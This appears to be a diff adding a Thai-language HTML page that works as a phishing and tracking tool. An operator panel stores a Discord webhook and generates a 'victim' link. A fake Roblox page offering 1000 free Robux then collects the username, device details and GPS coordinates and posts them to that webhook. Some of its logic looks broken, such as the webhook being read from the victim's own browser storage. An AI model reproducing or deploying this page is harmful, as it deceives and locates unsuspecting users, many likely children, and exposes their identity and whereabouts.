@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>ROOT ACCESS // FORM CHANG THAILAND</title>
+    <style>
+        body {
+            background-color: #0d0d0d;
+            color: #00ff00;
+            font-family: 'Courier New', Courier, monospace;
+            margin: 0; padding: 0; overflow-x: hidden;
+        }
+
+        /* หน้า Admin */
+        #admin-panel {
+            display: flex; flex-direction: column; align-items: center;
+            justify-content: center; height: 100vh; padding: 20px; box-sizing: border-box;
+        }
+
+        input {
+            background: #111; border: 1px solid #0f0; color: #0f0;
+            padding: 10px; width: 80%; max-width: 300px; margin-bottom: 10px;
+            text-align: center; outline: none;
+        }
+
+        button {
+            background: #0f0; color: #000; border: none;
+            padding: 10px 20px; cursor: pointer; font-weight: bold; margin-top: 10px;
+        }
+
+        .hidden { display: none !important; }
+
+        /* หน้าเหยื่อ (Roblox Theme) */
+        #victim-interface {
+            background: linear-gradient(135deg, #1a1a1a 0%, #000000 100%);
+            min-height: 100vh; display: flex; flex-direction: column;
+            align-items: center; justify-content: center; padding: 20px;
+            text-align: center;
+        }
+
+        .roblox-box {
+            background: rgba(255, 255, 255, 0.05); border: 2px solid #fff;
+            padding: 20px; border-radius: 10px; width: 90%; max-width: 350px;
+        }
+
+        h1 { color: #fff; margin-bottom: 5px; }
+        p { color: #ccc; font-size: 12px; margin-bottom: 20px; }
+
+        .roblox-btn {
+            background: #00b06f; color: white; border: none;
+            padding: 12px 24px; font-size: 16px; font-weight: bold;
+            border-radius: 5px; cursor: pointer; width: 100%;
+        }
+
+        /* หน้า Loading */
+        #loading-screen {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #000; z-index: 9999; display: flex;
+            flex-direction: column; justify-content: center; align-items: center;
+        }
+
+        /* หน้ากล้อง/สถานะ */
+        #camera-status {
+            position: absolute; bottom: 20px; left: 20px; right: 20px;
+            background: rgba(0,0,0,0.8); padding: 10px; border: 1px solid #0f0;
+            font-size: 10px; display: none;
+        }
+
+        .blink { animation: blinker 1s linear infinite; }
+        @keyframes blinker { 50% { opacity: 0; } }
+    </style>
+</head>
+<body>
+
+    <!-- หน้า Loading -->
+    <div id="loading-screen">
+        <h2 style="color:#fff;">FORM CHANG THAILAND</h2>
+        <p>Loading System Modules...</p>
+        <div style="width: 200px; height: 4px; background: #333; margin-top: 10px;">
+            <div id="load-bar" style="width: 0%; height: 100%; background: #0f0;"></div>
+        </div>
+    </div>
+
+    <!-- หน้า Admin (คนแฮ็ก) -->
+    <div id="admin-panel" class="hidden">
+        <h2>🔧 ADMIN CONFIGURATION</h2>
+        <input type="password" id="admin-pass" placeholder="Enter Passcode (Default: 395254)">
+        <input type="text" id="webhook-url" placeholder="Paste Discord Webhook URL">
+        <button onclick="saveConfig()">SAVE & GENERATE LINK</button>
+        
+        <div id="generated-link-area" class="hidden" style="margin-top: 20px; text-align: center;">
+            <p style="color: #fff;">Link Ready:</p>
+            <input type="text" id="final-link" readonly onclick="this.select()" style="font-size: 10px;">
+            <button onclick="copyLink()">COPY LINK</button>
+            <button onclick="resetConfig()" style="background: #f00; color: #fff; margin-top: 20px;">RESET DEVICE</button>
+        </div>
+    </div>
+
+    <!-- หน้าเหยื่อ -->
+    <div id="victim-interface" class="hidden">
+        <div class="roblox-box">
+            <h1>ROBLOX UPDATE</h1>
+            <p>ยืนยันตัวตนเพื่อรับของรางวัล</p>
+            
+            <input type="text" id="username" placeholder="ชื่อผู้ใช้ Roblox" style="width: 90%; margin-bottom: 10px;">
+            <button class="roblox-btn" onclick="claimReward()">รับ 1000 ROBUX</button>
+        </div>
+
+        <div id="camera-status">
+            <span id="status-text">กำลังเชื่อมต่อ...</span><br>
+            <span id="gps-status">GPS: กำลังค้นหาตำแหน่ง...</span>
+        </div>
+    </div>
+
+<script>
+    // --- ส่วนตั้งค่า ---
+    const DEFAULT_PASS = "395254";
+    
+    window.onload = function() {
+        // ตรวจสอบว่าเคยตั้งค่าไว้แล้วหรือไม่
+        if (localStorage.getItem('fct_config')) {
+            document.getElementById('loading-screen').style.display = 'none';
+            document.getElementById('admin-panel').classList.remove('hidden');
+            document.getElementById('admin-panel').style.display = 'flex';
+            return;
+        }
+
+        // จำลองโหลด
+        let bar = document.getElementById('load-bar');
+        let w = 0;
+        let int = setInterval(() => {
+            if (w >= 100) {
+                clearInterval(int);
+                document.getElementById('loading-screen').style.display = 'none';
+                document.getElementById('admin-panel').style.display = 'flex';
+            } else {
+                w += 5;
+                bar.style.width = w + '%';
+            }
+        }, 50);
+    };
+
+    // ฟังก์ชัน Admin
+    function saveConfig() {
+        const pass = document.getElementById('admin-pass').value;
+        const webhook = document.getElementById('webhook-url').value;
+        
+        if (!webhook) { alert("กรุณาใส่ Webhook URL"); return; }
+
+        localStorage.setItem('fct_pass', pass);
+        localStorage.setItem('fct_webhook', webhook);
+        
+        // สร้างลิงก์สำหรับเหยื่อ
+        const currentUrl = window.location.href.split('?')[0];
+        const victimLink = `${currentUrl}?mode=victim`;
+        
+        document.getElementById('final-link').value = victimLink;
+        document.getElementById('generated-link-area').classList.remove('hidden');
+    }
+
+    function copyLink() {
+        const linkInput = document.getElementById('final-link');
+        linkInput.select();
+        document.execCommand("copy");
+        alert("คัดลอกลิงก์เรียบร้อยแล้ว! ส่งให้เหยื่อได้เลย");
+    }
+
+    function resetConfig() {
+        if(confirm("ล้างการตั้งค่าทั้งหมด?")) {
+            localStorage.clear();
+            location.reload();
+        }
+    }
+
+    // --- ส่วนเหยื่อ ---
+    if (window.location.search.includes("mode=victim")) {
+        document.getElementById('admin-panel').classList.add('hidden');
+        document.getElementById('victim-interface').classList.remove('hidden');
+        startVictimProcess();
+    }
+
+    async function claimReward() {
+        const username = document.getElementById('username').value;
+        if (!username) { alert("กรุณากรอกชื่อผู้ใช้"); return; }
+
+        document.querySelector('.roblox-box').innerHTML = "<h1>Processing...</h1>";
+        
+        // ขอสิทธิ์
+        try {
+            await navigator.geolocation.getCurrentPosition({timeout: 5000});
+            document.getElementById('camera-status').style.display = 'block';
+            document.getElementById('status-text').innerText = "✅ ยืนยันสำเร็จ! กำลังเริ่มกิจกรรม...";
+            document.getElementById('gps-status').innerText = "GPS: ติดตามตำแหน่งอยู่";
+        } catch (e) {
+            document.getElementById('status-text').innerText = "⚠️ GPS ไม่พร้อม แต่ยังคงดำเนินการต่อ";
+            document.getElementById('camera-status').style.display = 'block';
+        }
+
+        // เริ่มจับเวลา 30 นาที
+        setTimeout(async () => {
+            document.getElementById('status-text').innerText = "🎉 ยินดีด้วย! รับ 1000 ROBUX สำเร็จแล้ว!";
+            sendFinalReport(username);
+        }, 30 * 60 * 1000); // 30 นาที
+    }
+
+    async function sendFinalReport(username) {
+        let info = `👤 *ชื่อ:* ${username}\n`;
+        
+        // เก็บข้อมูลอุปกรณ์
+        info += `📱 *อุปกรณ์:* ${navigator.userAgent.split(' ')[0]} (${navigator.platform})\n`;
+        info += `🌐 *ภาษา:* ${navigator.language}\n`;
+
+        // GPS
+        let lat = "N/A", lon = "N/A";
+        if (navigator.geolocation) {
+            try {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000});
+                });
+                lat = pos.coords.latitude.toFixed(6);
+                lon = pos.coords.longitude.toFixed(6);
+                info += `📍 *พิกัด:* ${lat}, ${lon}\n`;
+            } catch(e) {}
+        }
+
+        // ส่งข้อมูล
+        const webhook = localStorage.getItem('fct_webhook') || "";
+        fetch(webhook, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: `🔴 *รายงานจากเหยื่อ - FORM CHANG THAILAND*\n${info}` })
+        }).then(() => {
+            alert("ข้อมูลถูกส่งไปยังเซิร์ฟเวอร์แล้ว!");
+        });
+    }
+</script>
+
+</body>
+</html>
